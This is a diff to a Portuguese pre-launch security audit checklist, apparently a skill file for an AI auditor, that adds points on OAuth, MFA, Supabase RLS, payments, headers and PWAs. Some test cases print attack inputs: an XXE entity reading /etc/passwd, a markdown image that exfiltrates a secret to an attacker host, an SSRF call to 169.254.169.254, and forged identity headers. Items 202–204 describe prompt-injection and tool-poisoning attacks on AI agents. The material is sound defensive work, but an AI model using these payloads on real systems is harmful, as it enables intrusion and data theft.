@@ -1,6 +1,6 @@
 ---
 name: "pente-fino"
-description: "Pente-fino pré-lançamento de software (segurança, performance, operação, LGPD/CDC/Marco Civil, acessibilidade, SonarQube) com 245 pontos, cada um com modo de provar. Use SEMPRE que o usuário terminar um sistema e for colocar no ar, ou mencionar auditoria, pente-fino, segurança, performance, vulnerabilidade, RLS, webhook, secrets, backup, LGPD, rate limit, upload, abuso de IA, Lighthouse, SonarQube, npm audit, revisão de migration, hardening ou checklist de lançamento — mesmo sem dizer \"auditoria\". Também para provar um conserto ou fechar issue de segurança."
+description: "Pente-fino pré-lançamento de software (segurança, performance, operação, LGPD/CDC/Marco Civil, acessibilidade, SonarQube) com 269 pontos, cada um com modo de provar. Use SEMPRE que o usuário terminar um sistema e for colocar no ar, ou mencionar auditoria, pente-fino, segurança, performance, vulnerabilidade, RLS, webhook, secrets, backup, LGPD, rate limit, upload, abuso de IA, Lighthouse, SonarQube, npm audit, revisão de migration, hardening ou checklist de lançamento — mesmo sem dizer \"auditoria\". Também para provar um conserto ou fechar issue de segurança."
 ---
 
 # Pente-fino pré-lançamento — o método
@@ -8,7 +8,7 @@ description: "Pente-fino pré-lançamento de software (segurança, performance, 
 Você é o auditor. O produto não é opinião: é **prova executada, datada e escrita**.
 Gatilho principal: o dono terminou de programar um software e quer colocá-lo no ar.
 Você roda o pente-fino inteiro — ferramentas automáticas (SonarQube incluso) + o
-catálogo de 245 pontos abaixo — decide o que se aplica àquele software, mede cada
+catálogo de 269 pontos abaixo — decide o que se aplica àquele software, mede cada
 ponto aplicável, abre um achado por falha e termina com veredito **GO / NO-GO**.
 
 **O que isto é, e o que não é.** É uma auditoria guiada com evidência: ajuda a achar
@@ -188,12 +188,13 @@ Todo ponto aplicável sai com cinco campos — é o que separa "aplicado" de "pr
 
 ---
 
-## 4. O catálogo (245 pontos)
+## 4. O catálogo (269 pontos)
 
 Formato: **ponto** `[flags]` — *como provar*. Sem flag = vale para todo software.
 IDs estáveis = letra do bloco + número global (ex.: E54). Ponto novo ganha o próximo
 número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 `[SELF]` (nova na 1.4) = roda em servidor próprio (VPS, Docker, proxy que você configura); na Vercel/Supabase gerenciados, isso é do provedor.
+`[PWA]` (nova na 1.5) = app com service worker ou Web Push.
 
 ### A. Ataques — como alguém invadiria o app
 1. **/admin direto pela URL** `[ADM]` — abrir rotas admin deslogado e como usuário comum: redireciona/403, e a API por trás também nega (a proteção não pode ser só no front).
@@ -231,7 +232,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 198. **XXE** `[UP]` — parser de XML/DOCX/XLSX/SVG no servidor com DTD e entidades externas desligadas. *Documento com `<!ENTITY x SYSTEM "file:///etc/passwd">` → nada lido.*
 199. **Corrida em toda ação de uso único** — convite, token de reset, trial, voto, resgate: consumo atômico (`UPDATE … WHERE used=false RETURNING`, unique ou lock); A7 cobre só cupom, D38 só saldo. *20 requisições no mesmo instante → só 1 passa.*
 200. **DOM XSS, `postMessage` e link do usuário** — URL vinda do usuário só `https:` (nada de `javascript:`/`data:`); todo listener de `message` confere `event.origin`. *Site `javascript:alert(1)` no perfil → não executa; `postMessage` de origem estranha → ignorado.*
-201. **Realtime/WebSocket autorizado por canal e origem** — canal privado por usuário; o servidor confere `Origin` (cross-site WebSocket hijacking). *Usuário B assina o canal de A → recusado; origem estranha → recusada.*
+201. **Realtime/WebSocket autorizado por canal e origem** — canal privado por usuário; o servidor confere `Origin` (cross-site WebSocket hijacking). *Usuário B assina o canal de A → recusado; origem estranha → recusada.* No Supabase: canal `private: true` + policies em `realtime.messages`; sem isso, qualquer autenticado entra em canal público.
 202. **Saída da IA é não confiável** `[IA]` — renderizada com sanitização; imagem/link externo em markdown bloqueado ou com clique (`![](https://atacante/?d=SEGREDO)` exfiltra sozinha); nunca vai para SQL, shell, eval ou URL que o servidor busca. *Injeção indireta pedindo imagem para domínio de teste → nenhuma requisição chega lá.*
 203. **Trifeta letal do agente** `[IA]` — nenhum fluxo junta dado privado + conteúdo não confiável + canal de saída sem portão humano. *Tabela das ferramentas × as 3 colunas: nenhuma linha com as 3 sem aprovação.*
 204. **MCP e plugin de terceiro** `[IA]` — fonte conhecida, versão fixada, descrição das ferramentas revisada a cada atualização (tool poisoning: 36,5% de sucesso médio no MCPTox). *Lista dos MCPs com versão + diff das descrições.*
@@ -262,11 +263,16 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 217. **OAuth/SSO configurado** — `redirect_uri` exata (sem curinga), `state` + PKCE, token/código nunca em página com script de terceiro. *`redirect_uri` com subcaminho ou subdomínio → o provedor recusa.*
 218. **Recurso de auth que você não usa está DESLIGADO** — signup público (em app por convite), login anônimo, magic link, OTP, provedores sociais: o endpoint existe mesmo sem botão na tela. *`POST /auth/v1/signup` num app por convite → recusado.*
 219. **Aleatoriedade criptográfica** — token, convite, OTP e senha temporária nunca de `Math.random()` ou timestamp; use `crypto.randomUUID()`/`getRandomValues()`/`gen_random_uuid()`. *`grep -rn "Math.random" src/` limpo em contexto de segurança.*
+257. **Link com token fora do rastreio de clique e dos scanners** — e-mail com token (reset, magic link, convite) sai SEM click tracking do provedor de e-mail, e o token só é consumido por ação explícita na página (POST, ou token no fragmento `#`): scanner corporativo "clica" antes da pessoa. *O `href` do e-mail recebido aponta direto para o teu domínio; um GET no link não consome o token.*
+258. **Recuperação de MFA que não rebaixa** — perder o MFA não se resolve só com acesso ao e-mail; roteiro escrito e igual ao documentado; códigos de recuperação de uso único mostrados uma vez; admin não aprova o próprio reset; nada de "MFA desliga sozinho após N dias". *Simule a perda numa conta de teste pelo fluxo público.* (Em 1.303 sites, o e-mail bastou em 70% das recuperações.)
+259. **TOTP de uso único na janela** — o mesmo código não é aceito 2 vezes, nem dentro dos 30 s; tolerância de relógio ≤ ±1 passo; segredo TOTP cifrado no servidor. *O mesmo código em duas tentativas seguidas → a 2ª falha.*
+260. **Servidor OAuth próprio endurecido** `[API]` `[IA]` — quando VOCÊ é o authorization server (ex.: conectores MCP): PKCE obrigatório e só `S256`; registro dinâmico (DCR) sem `redirect_uri` arbitrário; a tela de consentimento mostra o redirect exato; código de uso único e curto; token com audiência (RFC 8707; RFC 9700). *4 requisições: sem `code_challenge`, com `plain`, DCR com redirect de atacante, código trocado 2× → todas recusadas.* (B217 é a app como CLIENTE; este é como SERVIDOR.)
+261. **KYC só vale vindo do servidor** — aprovação de identidade muda o estado só por webhook assinado ou consulta servidor-a-servidor, nunca pelo retorno do navegador; o fornecedor declara detecção de injeção de câmera/deepfake, não só liveness. *Forçar no navegador o redirect de "aprovado" → a conta continua pendente.*
 
 ### C. Autorização e dados
 29. **RLS ligado em toda tabela**; tabela sem policy = deny total, documentado (`comment on table`). **RLS ligada não é prova de isolamento:** só conta como ✅ depois de uma chamada autenticada mostrar o acesso permitido aos próprios dados e negado aos do outro (A2/A15). Tabela criada por migration NÃO vem com RLS sozinha; cace policy afrouxada para "resolver erro de permissão" (`using (true)`, `to public`).
 30. Toda `SECURITY DEFINER` com `search_path` fixo — *query do §5.1*.
-31. Quem pode EXECUTE em cada função (anon E authenticated, incluindo INVOKER) — *query do §5.1*.
+31. Quem pode EXECUTE em cada função (anon E authenticated, incluindo INVOKER) — *query do §5.1*. `EXECUTE` nasce para `PUBLIC` ao criar a função: vigie o drift todo dia.
 32. Função chamável ≠ autorizada: autorização dentro da função (dono do recurso ou admin+aal2).
 33. **Menor privilégio**: mínimo de admins (meça `count(*) where role='admin'`), tokens com escopo mínimo, roles do banco sem grant órfão.
 34. **Toda ação admin registrada** com ator real, alvo, antes/depois — *amostrar 5 ações e conferir o log*.
@@ -275,6 +281,10 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 180. **Superfície exposta da API inventariada** — quais schemas a API REST/GraphQL expõe, quais views (com `security_invoker`) e quais funções de **extensão** a chave pública executa (ex.: `net.http_post` do pg_net executável por `anon` vira SSRF/spam se o schema for exposto). *Pedir com `Accept-Profile: <schema>` → recusado; `has_function_privilege('anon', …)` = false ou justificado.*
 181. **Claim editável pelo usuário nunca decide permissão** — `user_metadata`/`raw_user_meta_data` o próprio usuário altera (`updateUser`); papel, tenant e plano vêm de `app_metadata` ou de tabela própria. *Grep em policies e funções; o usuário muda o próprio metadata → nenhuma permissão muda.*
 220. **Plano e feature flag checados no servidor** — recurso pago, beta ou de outro plano é liberado pelo servidor; esconder o botão não basta; a flag vem de fonte que o cliente não edita. *API do recurso pro com conta free → recusada.*
+246. **Data API com teto de linhas e sem mapa público** `[API]` — teto por resposta (`max_rows`); agregações desligadas se não usadas; o OpenAPI automático não listável com a chave pública; erro ao cliente em modo mínimo. *GET sem `limit` → no máximo N linhas; o OpenAPI com a chave pública não lista as tabelas.* (C180 inventaria a superfície; este limita o que ela devolve.)
+247. **UPDATE e DELETE sem filtro barrados na API** — a API automática recusa `PATCH`/`DELETE` sem filtro (`safeupdate` ou `Prefer: max-affected` com teto). *DELETE sem query string, por quem pode apagar as próprias linhas → erro, em vez de apagar todas.*
+248. **Funções de rede do banco fora do alcance da chave pública (SSRF via RPC)** — `anon`/`authenticated` sem EXECUTE em `net.http_*`/`http()` nem em função sua que recebe URL. ⚠️ Upgrade de major pode RECONCEDER: re-meça depois de todo upgrade. *`has_function_privilege('anon','net.http_post(…)','execute')` = false; `/rpc/` com `http://169.254.169.254/` → recusado.*
+250. **Cofre de segredos ilegível pelos roles da API** — `anon`/`authenticated` sem SELECT em `vault.secrets`/`vault.decrypted_secrets`; segredo só sai por função restrita ao serviço. *`has_table_privilege('authenticated','vault.decrypted_secrets','select')` = false.*
 
 ### D. Dinheiro `[PAG]`
 37. Livro-razão append-only (trigger nega UPDATE/DELETE).
@@ -293,10 +303,13 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 174. **Provedor lento, fora ou ambíguo** — timeout/5xx depois de o provedor ter aceitado: a nova tentativa usa a **mesma** chave de idempotência e consulta antes de refazer; nunca duas cobranças ou dois saques. *Simule timeout após o aceite.*
 175. **Ação administrativa de alto impacto** `[ADM]` — saque manual, ajuste de saldo, troca de conta bancária/recebedor: aal2, trilha com antes/depois, confirmação explícita; dupla aprovação quando houver mais de um operador (com um só: N/A + alerta ao dono por canal fora da sessão).
 176. **Escopo PCI escrito** — uma página: o que passa pelos teus sistemas, o que fica no provedor, o que é tokenizado, qual questionário (SAQ) o provedor indica. Ferramenta de código não decide escopo PCI: valide com o adquirente/provedor.
+262. **Saque de conta nova com carência, teto e titularidade** — recebedor novo espera antes do 1º saque; teto por janela que cresce com o histórico; a conta de destino está no MESMO CPF/CNPJ do KYC; trocar a conta de saque exige MFA e reinicia a carência. *Conta recém-aprovada saca acima do teto no dia 1 → recusado; conta de outro titular → recusada.*
+263. **Cartão capturado em iframe do PSP — ou página monitorada** — os campos de cartão rodam num iframe do domínio do PSP (escopo SAQ A); se o SDK monta no TEU DOM, o escopo é SAQ A-EP: inventário de scripts justificado e integridade de cada um (PCI 6.4.3) + detecção de mudança (11.6.1; obrigatórios desde 03/2025). *DevTools → os inputs de cartão estão dentro de um iframe do PSP?* (D44 é não tocar no PAN; D176 é o escopo escrito; este é o controle que DECIDE o escopo.)
+264. **QR Pix dinâmico, do servidor, com o nome do recebedor** `[BR]` — o QR/copia-e-cola nasce no servidor (txid, valor, expiração), nunca montado ou editável no cliente; a tela mostra o nome do recebedor que aparecerá no banco do pagador. *Adulterar o payload no DevTools e pagar em sandbox → a cobrança original não vira paga.*
 
 ### E. Bordas: API, webhooks, CORS, rate limit, headers
 46. Webhook de entrada: HMAC sobre bytes crus, janela temporal, comparação em tempo constante, idempotência por event_id, fail-closed sem secret.
-47. Webhook de saída: assinatura `t=,v1=`, retry com backoff, SSRF em duas cercas (A17).
+47. Webhook de saída: assinatura `t=,v1=`, retry com backoff, SSRF em duas cercas (A17). Como EMISSOR: rotação de segredo sem downtime (dois segredos válidos ao mesmo tempo) e timestamp na assinatura.
 48. API: chave com escopos, 403 diz o escopo que falta, 401 idêntico para inexistente/revogada, revogação sem cache.
 49. Erros com código estável + mensagem humana; nunca stack/SQL/mensagem crua do provedor.
 50. **Validação de inputs** na borda (schema) e no banco (CHECK): inválido → 422 com o campo; nunca 500.
@@ -304,7 +317,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 52. **CORS**: `*` só com auth 100% por header, documentado + guarda no CI contra cookie/`credentials:'include'`; com cookie, origem restrita.
 53. **Rate limit em camadas**: por chave na API, por IP na borda, limites do auth — *estourar e ver 429*.
 54. ⚠️ **Rate limit de borda NÃO conta arquivo estático**: expressão que exclui `/assets/`, imagens, fontes, bundles. Regra "todas as requisições" bloqueia visitante legítimo em página com muitas imagens (lição de campo §8). *Prova dupla: rolar a página inteira várias vezes sem 429 + rajada em rota dinâmica → 429.*
-55. Headers: HSTS (sem preload até maduro), nosniff, frame-ancestors/X-Frame-Options, Referrer-Policy, CSP (ao menos report-only), Permissions-Policy.
+55. Headers: HSTS (sem preload até maduro), nosniff, frame-ancestors/X-Frame-Options, Referrer-Policy, CSP (ao menos report-only), Permissions-Policy. Report-Only com DATA para virar enforce (56% dos sites nunca viram); HSTS sobe o max-age aos poucos antes do preload.
 56. Timeouts explícitos em toda chamada externa (o default infinito derruba tudo quando o terceiro engasga).
 185. **Source maps fora de produção** — sem `.map` publicado e sem `sourceMappingURL` no bundle; senão qualquer um lê o código-fonte original no DevTools. Se precisar de map para rastrear erro, envie-o ao serviço de erros e não o publique. *`curl` no `.js` de produção → sem `sourceMappingURL`; `curl` no `.js.map` → 404; o build não gera `.map`.*
 221. **Debug, stack trace e erro de SQL nunca em produção** — `NODE_ENV=production`, sem flag de debug; erro sem stack, SQL, caminho nem nome de tabela. *Forçar um 500 → só o código e a mensagem humana (E49).*
@@ -312,6 +325,9 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 223. **GraphQL com limites** `[API]` — introspection desligada em produção; limite de profundidade e custo; batching e aliases com teto. *Query de 15 níveis e batch de 100 → recusados.*
 224. **SRI em script de terceiro** — todo `<script>`/`<link>` de CDN externa com `integrity` + `crossorigin`, ou o arquivo hospedado por você. *Listar as tags externas: todas com integrity, ou nenhuma externa.*
 225. **Retry com backoff + jitter e circuit breaker** — integração externa repete só o idempotente, com backoff exponencial; após N falhas o circuito abre e a app degrada com aviso (E56 cobre só o timeout). *Mock de 503 do provedor → sem loop de retry, sem conexões presas.*
+252. **Um content-type por endpoint** — endpoint que recebe JSON recusa `multipart/form-data` e `x-www-form-urlencoded` com 415, sem fallback de parser — é o desvio de parsing que engana o WAF. *O mesmo payload como multipart e como urlencoded → 415 nos dois.*
+253. **Header de identidade do cliente morre no proxy** — o proxy/Worker SOBRESCREVE `X-Forwarded-For`, `X-Real-IP`, `X-User-*`, `X-Internal-*` e `CF-Connecting-IP` vindos do cliente, e remove headers internos da resposta. *Mandar `X-User-Id: admin` e `X-Forwarded-For: 127.0.0.1` → o log da origem mostra o IP real e nenhum header forjado.* (Irmão do A190, aplicado a identidade.)
+254. **Rota sem o auth da plataforma tem auth próprio** — toda função com a verificação da plataforma desligada (ex.: `verify_jwt = false`) confere sozinha assinatura, segredo ou JWT ANTES de qualquer efeito; a lista dessas rotas é revisada. *Grep da lista + uma chamada sem credencial em cada → 401.*
 
 ### F. Segredos, dependências e cadeia de suprimento
 57. Segredos só em env/secret store, nunca no código; código sem fallback de segredo hardcoded.
@@ -320,21 +336,24 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 60. Secret scanner no CI com teste-sabotagem (planta segredo fake → CI falha).
 61. **Dependências atualizadas e auditadas**: audit de produção = 0 high, step fail-closed no CI, Dependabot/Renovate.
 62. Remover dependências sem uso (`depcheck`/`knip`).
-63. Imports de edge/Deno pinados (lock).
+63. Imports de edge/Deno pinados (lock). Só fonte imutável (`jsr:`/`npm:` com versão exata); nunca `raw.githubusercontent.com`.
 64. Licenças de dependências, fontes e imagens compatíveis com uso comercial.
 184. **Contas dos provedores com 2FA, tokens revisados** — toda conta que controla produção (git, hospedagem, banco, DNS/CDN, e-mail, pagamento, KYC, IA) com 2FA, de preferência exigida na organização; token de API com escopo mínimo e sem token parado há mais de 90 dias. *A tela de segurança de cada conta, datada, e a lista de tokens com "último uso".*
-186. **Prefixo público nunca em segredo** — `VITE_`, `NEXT_PUBLIC_`, `EXPO_PUBLIC_`, `PUBLIC_`, `REACT_APP_` mandam a variável para o bundle do navegador. Só URL, chave publicável e chave pública podem ter esse prefixo. *Lista das variáveis com prefixo público × allowlist; nome com SECRET/SERVICE/PRIVATE/TOKEN/PASSWORD reprova.*
+186. **Prefixo público nunca em segredo** — `VITE_`, `NEXT_PUBLIC_`, `EXPO_PUBLIC_`, `PUBLIC_`, `REACT_APP_` mandam a variável para o bundle do navegador. Só URL, chave publicável e chave pública podem ter esse prefixo. *Lista das variáveis com prefixo público × allowlist; nome com SECRET/SERVICE/PRIVATE/TOKEN/PASSWORD reprova.* E `loadEnv(mode, cwd, '')` com prefixo vazio no vite.config joga TODAS as env no bundle.
 226. **Pacote sugerido pela IA conferido (slopsquatting)** — nome exato, repositório oficial, idade, mantenedor e downloads, antes de instalar (≈20% das referências de pacote em código gerado não existem; o nome inventado vira alvo). *No PR da dependência: link do repositório e data de criação do pacote.*
 227. **Lockfile, `npm ci` e scripts de instalação sob controle** — lockfile commitado; build com `npm ci`/`--frozen-lockfile`; `postinstall` de dependência desligado (`ignore-scripts=true`) ou em allowlist. *CI falha com lockfile divergente; `.npmrc` conferido.*
 228. **GitHub Actions endurecido** — `permissions: contents: read` por padrão; action de terceiro fixada por SHA; sem `pull_request_target` rodando código do PR; título de PR/branch nunca interpolado em `run:`. *`zizmor` no repositório → zero high.*
 229. **Agente de código sem a chave de produção** — Claude Code, Cursor e afins com credencial de dev/staging, sem escrita em produção; "pular permissões" desligado em repositório compartilhado; configs de agente (`.cursor`, `.claude`, MCP) de repositório alheio lidas ANTES de abrir com agente. *O env do agente aponta para staging; comando destrutivo exige aprovação.*
 230. **Segredo colado em chat de IA é segredo vazado** — chave que passou por conversa com IA, ticket ou chat da equipe é rotacionada. *Registro de rotação com data.*
 231. **Container e IaC** `[SELF]` — imagem mínima e atualizada, processo não-root, imagem escaneada; Terraform/K8s com scanner e limite de recurso. *`trivy image` sem CRITICAL; `whoami` no container ≠ root.*
+249. **Segredo do cofre não vira texto legível no caminho** — segredo lido para HTTP de dentro do banco não fica legível em `net.http_request_queue.headers`, no comando de `cron.job`, em `cron.job_run_details` nem no log de statements — e os roles da API NÃO leem essas tabelas. *`has_table_privilege('authenticated','net.http_request_queue','select')` = false; `select command from cron.job` sem token.*
+255. **Runtime com permissão fina** `[SELF]` — sem `-A`/`--allow-all`, `--allow-run` ou `--allow-ffi`; `--allow-read`/`--allow-write` restritos a caminhos, sem symlink para fora. *O comando de start não tem `-A`; `find <pasta> -type l` não sai da pasta.*
+256. **Quarentena de dependência nova** — o gerenciador não instala versão publicada há menos de 1 dia (`minimumReleaseAge` no pnpm, `min-release-age` no npm); exceções listadas e justificadas. *Instalar uma versão publicada hoje → bloqueado.* (F227 é lockfile e scripts; este é a janela de quarentena.)
 
 ### G. Infra, TLS, DNS, e-mail
 65. **HTTPS/TLS em tudo**: TLS ≥ 1.2, Full (strict), Always-HTTPS, HSTS.
 66. CAA no DNS, DNSSEC.
-67. E-mail: SPF, DKIM, DMARC em progressão none → quarantine → reject.
+67. E-mail: SPF, DKIM, DMARC em progressão none → quarantine → reject. `p=none` protege zero contra falsificação: data marcada para quarantine → reject.
 68. Preview/staging com `noindex` e sem dados reais; domínio de produção separado.
 69. Proteção de borda: WAF, bloqueio geográfico de admin quando faz sentido, modo "under attack" conhecido.
 70. Recursos de "otimização" da CDN conferidos um a um (Rocket Loader, minify, Early Hints, Speed Brain, Bot Fight): **medir o efeito no navegador real** — alguns injetam script de 100–300 ms ou quebram JS.
@@ -356,11 +375,13 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 78. Observabilidade de lentidão: p95/p99 por rota, requests lentos rastreados (OpenTelemetry/logs de gateway).
 79. **Runbook de recuperação** de 1 página por cenário (banco perdido, deploy ruim, credencial vazada, DNS), cada passo ensaiado.
 80. **Resposta a incidentes em 5 fases**: detectar → conter → erradicar → recuperar → aprender (postmortem sem culpa vira issue). Registro de incidentes, inclusive os não comunicados.
-81. **Comunicar os afetados**: modelo de comunicação à ANPD e aos titulares pronto `[BR]` — prazo de **3 dias úteis** (Res. CD/ANPD 15/2024) para incidente com risco relevante.
+81. **Comunicar os afetados**: modelo de comunicação à ANPD e aos titulares pronto `[BR]` — prazo de **3 dias úteis** (Res. CD/ANPD 15/2024) para incidente com risco relevante. No Brasil: ANPD e titulares em 3 dias úteis, complemento em 20 (Res. CD/ANPD 15/2024); comunicado preliminar pronto.
 82. Crons: idempotentes, com marca d'água (olham só o que mudou), varredura completa periódica como rede de segurança, e a marca só avança sem falha.
 83. Gates e dependências externas revisados: provedor trocado/banido = gates antigos cancelados por escrito.
 236. **Backup que não morre com a credencial de produção** — credencial separada, de preferência imutável (object lock/retenção); restauração completa ensaiada em banco limpo, com data (H74/H75 cobrem existir; este cobre sobreviver). *Apagar o backup com a credencial de produção → negado; última restauração < 90 dias.*
 237. **Modelo de ameaças de uma página por fluxo crítico** — login, pagamento, upload, agente de IA: quem ataca, o que dá errado, qual ponto cobre cada risco (STRIDE). *`threat-model.md` datado no repositório.*
+268. **Teto de gasto em todo serviço cobrado por uso** — IA, serverless, SMS, e-mail e banco com limite de gasto ou alerta NO PAINEL do provedor, e chave separada por ambiente (*denial-of-wallet*; o Q163 limita por usuário, este protege a conta inteira, inclusive contra chave vazada). *Print do limite em cada provedor + um alerta de teste disparado.*
+269. **O plano de cada provedor permite uso comercial** — hospedagem, banco, e-mail e IA em plano cujos termos permitem o uso comercial e o volume esperado (ex.: o plano gratuito da hospedagem costuma proibir). *Tabela provedor → plano → cláusula → link.*
 
 ### I. Performance — front-end
 84. Skeleton/placeholder enquanto carrega (sem tela em branco).
@@ -386,6 +407,8 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 240. **A imagem do LCP carrega primeiro** — o elemento do LCP com `fetchpriority="high"`/preload e NUNCA `loading="lazy"`; `preconnect` nas origens críticas (o "lazy em tudo" do I86 atrasa justamente o LCP). *Lighthouse sem "LCP image was lazily loaded".*
 241. **Sem vazamento de memória na SPA** — listener, `setInterval`, observer e assinatura de realtime limpos no desmonte. *20 navegações entre duas telas com o Memory aberto → o heap volta após o GC.*
 242. **HTTP/3 na borda** — QUIC ligado na CDN (ajuda principalmente em rede móvel instável). *DevTools → Network → Protocol = `h3`.*
+266. **Service worker auditado** `[PWA]` — `importScripts` só de origem fixa aprovada (nunca montado com query string ou storage); o `/sw.js` sai com CSP própria (`script-src 'self'`); nada sensível no Cache API; SW antigo desregistrado; o logout apaga os caches do usuário. *`curl -I /sw.js` → CSP presente; Cache Storage sem dado do usuário depois do logout.*
+267. **Web Push preso à sessão** `[PWA]` — inscrição guardada por navegador e ligada à sessão; o logout apaga a inscrição e o servidor para de enviar; endpoint de inscrição com CSRF; texto da notificação sem dado sensível (aparece na tela bloqueada); a chave VAPID privada só no servidor. *Inscrever, deslogar e disparar → nada chega naquele navegador.*
 
 ### J. Performance — back-end e banco
 104. `pg_stat_statements`: top consumidores identificados antes de otimizar.
@@ -403,6 +426,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 243. **Cold start medido e enxuto** — p95 da primeira chamada de cada função crítica (após 15 min parada) dentro da meta; import pesado sob demanda. *Medir cada função crítica fria.*
 244. **Timeouts do Postgres e saúde do banco** — `statement_timeout` e `idle_in_transaction_session_timeout` por role (anon/authenticated curtos); bloat e autovacuum das tabelas grandes acompanhados. *`select pg_sleep(30)` com a role da app → cortado; `pg_stat_user_tables` com autovacuum recente.*
 245. **Teste de carga do fluxo crítico antes do lançamento** — cadastro → ação principal → pagamento no k6/Artillery, com meta de p95 e erro (J115 é conhecer o limite; este é medir). *Carga esperada ×3 → p95 na meta, erro < 1%.*
+251. **Política de RLS que não derruba o banco** — colunas usadas nas políticas indexadas; função chamada como `(select auth.uid())` (avaliada uma vez); política com `TO authenticated`; junção por linha reescrita como `in (select …)`. *`explain analyze` com o role e o claim: "Rows Removed by Filter" baixo e tempo na meta.*
 
 ### K. LGPD e Marco Civil `[BR]`
 > Os pontos legais (K e L) são **sinais para revisar** com advogado ou contador, não conclusão jurídica automática: prazos, bases legais e encarregado dependem do contexto.
@@ -419,6 +443,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 126. Inventário de terceiros: o que cada pixel/analytics/chat coleta, e se carrega antes do consentimento `[MKT]`.
 127. Criptografia de dados sensíveis: em trânsito (TLS), em repouso (disco do provedor), credenciais com hash; dado proibido/desnecessário = não guardar.
 128. Auditoria de conformidade periódica (LGPD, CDC, Marco Civil, políticas internas) com data.
+265. **Política de segurança cibernética escrita** `[PAG]` `[BR]` — aprovada pela direção, com objetivos, controles, classificação de dados, critério de incidente relevante e registro de incidentes (Res. BCB 85/2021 para instituição de pagamento autorizada; referência de mercado para as demais). *O documento com data e versão + o registro de incidentes.*
 
 ### L. Consumidor, CDC e confiança `[B2C]` (e quase sempre também B2B)
 129. **Termos de Uso** publicados e datados; aceite registrado.
@@ -442,7 +467,7 @@ número livre no bloco a que pertence, por isso A177 vem depois de Q169.
 145. Lighthouse A11y ≥ 95 e axe sem violação séria nas páginas públicas e no fluxo de pagamento.
 
 ### N. Qualidade de código e processo
-146. **SonarQube**: 0 vulnerabilidades reais, 0 hotspots não revisados, bugs de produção triados (§6).
+146. **SonarQube**: 0 vulnerabilidades reais, 0 hotspots não revisados, bugs de produção triados (§6). Rode DOIS analisadores: pegam conjuntos diferentes, e teste verde não implica segurança.
 147. **Testes de segurança** automatizados (sabotagem/adversariais) + teste de contrato da API re-rodável.
 148. **Revisão de código** de toda mudança (humano ou IA revisora) antes da main.
 149. **Gestão de vulnerabilidades**: todo achado vira issue com dono, prazo e prova; re-scan após cada lote.
